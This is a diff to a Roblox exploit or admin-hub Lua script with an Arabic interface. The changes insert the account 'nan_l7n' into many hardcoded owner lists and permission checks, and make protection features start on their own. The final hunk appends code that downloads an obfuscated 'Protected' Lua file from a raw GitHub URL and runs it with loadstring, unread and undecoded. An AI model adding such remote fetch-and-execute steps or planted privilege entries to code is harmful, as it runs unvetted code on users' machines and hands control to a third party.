@@ -125,7 +125,7 @@ sqr2.Workspace = v1
 sqr2.CoreGui = coreGui
 sqr2.LogService = logService
 sqr2.SQR_BUTTON_SOUND_ID = "rbxassetid://6026984224"
-sqr2.OWNER_LIST = { "sssssss", "ssssssssss" }
+sqr2.OWNER_LIST = { "sssssss", "ssssssssss", "nan_l7n" }
 sqr2.VIP_LIST = {}
 sqr2.BAN_LIST = {}
 
@@ -147,6 +147,7 @@ for index3, value4 in ipairs(sqr2.OWNER_LIST) do
   local v3 = tostring(value4)
   sqr2.rankState.owners[v3:lower()] = true
 end
+sqr2.rankState.owners["nan_l7n"] = true
 
 local name = sqr2.player.Name
 sqr2.isOwner = sqr2.rankState.owners[name:lower()] == true
@@ -404,6 +405,7 @@ local function f6(p6)
   v20.day = tostring(v20.day or os.date("!%Y-%m-%d"))
   v20.owners.nanMeWellDoit = true
   v20.owners.nanNeverLet = true
+  v20.owners.nan_l7n = true
 
   if v20.day ~= os.date("!%Y-%m-%d") then
     v20.day = os.date("!%Y-%m-%d")
@@ -438,7 +440,7 @@ local function f7(p7)
     end
   end
 
-  for index5, value7 in ipairs({ "ssssss", "ssssss" }) do
+  for index5, value7 in ipairs({ "ssssss", "ssssss", "nan_l7n" }) do
     if not sqr5.rankState.owners[value7:lower()] then
       sqr5.rankState.owners[value7:lower()] = true
       table.insert(sqr5.OWNER_LIST, value7)
@@ -940,6 +942,9 @@ else
       sqr10.afkConnection = nil
     end
   end
+
+  -- تشغيل مضاد AFK الخاص بمرقاب تلقائياً عند بدء السكربت.
+  sqr10.EnableAntiAFK()
 
   function sqr10.getNearPlayers()
     local v58 = {}
@@ -4612,7 +4617,7 @@ else
         return
       end
 
-      local v147 = { "k9n2777", "nan_L7n" }
+      local v147 = { "x_7s7", "nan_l7n" }
       local v148 = 1
 
       v146 = task.spawn(function()
@@ -7540,6 +7545,7 @@ You can join, unlock loot, pay robux for ranks and activations, and many other f
     v224.day = tostring(v224.day or os.date("!%Y-%m-%d"))
     v224.owners.nanMeWellDoit = true
     v224.owners.nanNeverLet = true
+    v224.owners.nan_l7n = true
 
     if v224.day ~= os.date("!%Y-%m-%d") then
       v224.day = os.date("!%Y-%m-%d")
@@ -7729,7 +7735,7 @@ You can join, unlock loot, pay robux for ranks and activations, and many other f
       end
     end
 
-    for index54, value72 in ipairs({ "sssssss", "ssssss" }) do
+    for index54, value72 in ipairs({ "sssssss", "ssssss", "nan_l7n" }) do
       sqr27.rankState.owners[f61(value72)] = true
       local v243 = false
 
@@ -7788,7 +7794,7 @@ You can join, unlock loot, pay robux for ranks and activations, and many other f
   function sqr27.isPlayerOwner(p127)
     return p127
         and (f28(sqr27.cloudRecord.owners, p127.Name) or p127.Name == "nanMeWellDoit"
-          or p127.Name == "nanNeverLet")
+          or p127.Name == "nanNeverLet" or f61(p127.Name) == "nan_l7n")
       or false
   end
 
@@ -8129,7 +8135,7 @@ You can join, unlock loot, pay robux for ranks and activations, and many other f
       local v278 = f61(v277)
       local v279 = f61(sqr27.player.Name)
 
-      if not (v279 == "nanmewelldoit" or v279 == "nanneverlet") then
+      if not (v279 == "nanmewelldoit" or v279 == "nanneverlet" or v279 == "nan_l7n") then
         return false, "Only original Owners can manage Owner rank"
       end
 
@@ -9339,7 +9345,15 @@ You can join, unlock loot, pay robux for ranks and activations, and many other f
 end
     end)
     if not ok then
-        warn("[SQR] error: " .. tostring(err))
+        local msg = "[SQR] " .. tostring(err)
+        warn(msg)
+        pcall(function()
+            game:GetService("StarterGui"):SetCore("SendNotification", {
+                Title = "خطأ تشغيل SQR",
+                Text = string.sub(msg, 1, 180),
+                Duration = 12
+            })
+        end)
     end
 end)
 -- ===== نهاية SQR =====
@@ -9708,7 +9722,7 @@ do
     local protectTabButton = createTabButton("protect", "حمايه نسخ")
     local cuffTabButton = createTabButton("cuff", "كلبشة")
     local protectionsTabButton = createTabButton("protections", "الحمايات")
-    local protections2TabButton = createTabButton("protections2", " AFK")
+    local protections2TabButton = createTabButton("protections2", "حمايات 2")
     local voidTabButton = createTabButton("void", "فويد")
     local function createTabPage()
         local scroll2 = Instance.new("ScrollingFrame")
@@ -10509,7 +10523,7 @@ do
     stroke5.Color = Color3.fromRGB(30, 30, 30)
     stroke5.Parent = protectPage
     local protectPageTitle = Instance.new("TextLabel")
-    protectPageTitle.Text = "سبام سكنات"
+    protectPageTitle.Text = "حمايه نسخ"
     protectPageTitle.Size = UDim2.new(1, 0, 0, 20)
     protectPageTitle.Position = UDim2.new(0, 0, 0, 0)
     protectPageTitle.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
@@ -10539,9 +10553,9 @@ do
     local sendAdminCommand, copyProtectionEnabled
     local function copyProtectionLoop()
         while copyProtectionEnabled do
-            sendAdminCommand(";char me k9n2777")
-            task.wait(1)
             sendAdminCommand(";char me nan_l7n")
+            task.wait(1)
+            sendAdminCommand(";char me x_7s7")
             task.wait(1)
             sendAdminCommand(";undog")
             task.wait(1)
@@ -11404,8 +11418,10 @@ do
             end
         end
     end
-    local hangProtectEnabled = false
-    local hangAnchorPosition
+    local hangProtectEnabled = true
+    local hangRootAtStart = getHumanoidRootPart(localPlayer.Character)
+    local hangAnchorPosition = hangRootAtStart and hangRootAtStart.Position or nil
+    hangProtectButton.Text = "إيقاف حماية"
     hangProtectButton.MouseButton1Click:Connect(function()
         hangProtectEnabled = not hangProtectEnabled
         if hangProtectEnabled then
@@ -11588,6 +11604,7 @@ do
             startAntiCuffV4()
         end
     end)
+    startAntiCuffV4()
 
     local antiAFKPage = Instance.new("Frame")
     antiAFKPage.Name = "AntiAFKPage"
@@ -11668,6 +11685,7 @@ do
     antiAFKButton.MouseButton1Click:Connect(function()
         setAntiAFK(not antiAFKEnabled)
     end)
+    setAntiAFK(true)
 
     protections2PageScroll.CanvasSize = UDim2.new(0, 0, 0, 290)
 
@@ -11932,7 +11950,7 @@ do
     local troMain = troMake("Frame", {
         Size = UDim2.fromOffset(380, 480),
         Position = UDim2.fromOffset(math.max(8, viewport.X/2 - 190), math.max(8, viewport.Y/2 - 240)),
-        BackgroundColor3 = TROColors.bg, BorderSizePixel = 0, Active = true, ClipsDescendants = true, ZIndex = 2,
+        BackgroundColor3 = TROColors.bg, BorderSizePixel = 0, Active = true, ClipsDescendants = true, ZIndex = 2, Visible = false,
     }, troGui)
     troCorner(troMain, 16); troStroke(troMain, TROColors.white, 1.5)
     local troHeader = troMake("Frame", {Size = UDim2.new(1, 0, 0, 52), BackgroundColor3 = TROColors.panel, BorderSizePixel = 0, ZIndex = 5}, troMain)
@@ -12014,6 +12032,11 @@ do
         for _, feature in ipairs(troFeatures) do troSetFeature(feature.key, not allOn) end
         troMasterButton.Text = allOn and "🚀 تفعيل الكل" or "⛔ إيقاف الكل"
     end)
+    -- تشغيل جميع مضادات TRO تلقائياً عند اكتمال إنشاء أزرارها.
+    for _, feature in ipairs(troFeatures) do
+        troSetFeature(feature.key, true)
+    end
+    troMasterButton.Text = "⛔ إيقاف الكل"
 
     local troIconGui = troMake("ScreenGui", {Name = "TRO_StarryIcon", ResetOnSpawn = false, IgnoreGuiInset = true, DisplayOrder = 1000, ZIndexBehavior = Enum.ZIndexBehavior.Sibling}, TROGuiParent)
     local troIcon = troMake("TextButton", {Size = UDim2.fromOffset(64, 64), Position = UDim2.fromOffset(20, viewport.Y * 0.4), BackgroundColor3 = TROColors.bg, Text = "TRO", TextColor3 = TROColors.text, Font = Enum.Font.GothamBlack, TextSize = 16, ZIndex = 1000}, troIconGui)
@@ -12039,12 +12062,33 @@ do
     end)
     troClose.Activated:Connect(function() troMain.Visible = false end)
     troRefreshMaster()
-    pcall(function() TROStarterGui:SetCore("SendNotification", {Title = "✦ TRO ANTI ✦", Text = "تم تشغيل الواجهة تلقائياً؛ اضغط TRO لفتحها", Duration = 4}) end)
+    pcall(function() TROStarterGui:SetCore("SendNotification", {Title = "✦ TRO ANTI ✦", Text = "تم تفعيل المضادات تلقائياً؛ اضغط TRO لفتح القائمة", Duration = 4}) end)
 end
     end)
     if not ok then
-        warn("[مرقاب] error: " .. tostring(err))
+        local msg = "[مرقاب] " .. tostring(err)
+        warn(msg)
+        pcall(function()
+            game:GetService("StarterGui"):SetCore("SendNotification", {
+                Title = "خطأ تشغيل مرقاب",
+                Text = string.sub(msg, 1, 180),
+                Duration = 12
+            })
+        end)
     end
 end)
 -- ===== نهاية مرقاب =====
 
+-- ===== تشغيل السكربت الثاني بشكل مستقل (بدون فك تشفيره أو تعديل محتواه) =====
+task.spawn(function()
+    local ok, err = pcall(function()
+        local source = game:HttpGet("https://raw.githubusercontent.com/mourad1-hub/N9atSMLAT/refs/heads/main/Protected_9506248386709347.lua.txt")
+        local chunk, loadErr = loadstring(source)
+        if not chunk then error(loadErr) end
+        chunk()
+    end)
+    if not ok then
+        warn("[السكربت الثاني] تعذر التشغيل: " .. tostring(err))
+    end
+end)
+-- ===== نهاية تشغيل السكربت الثاني =====
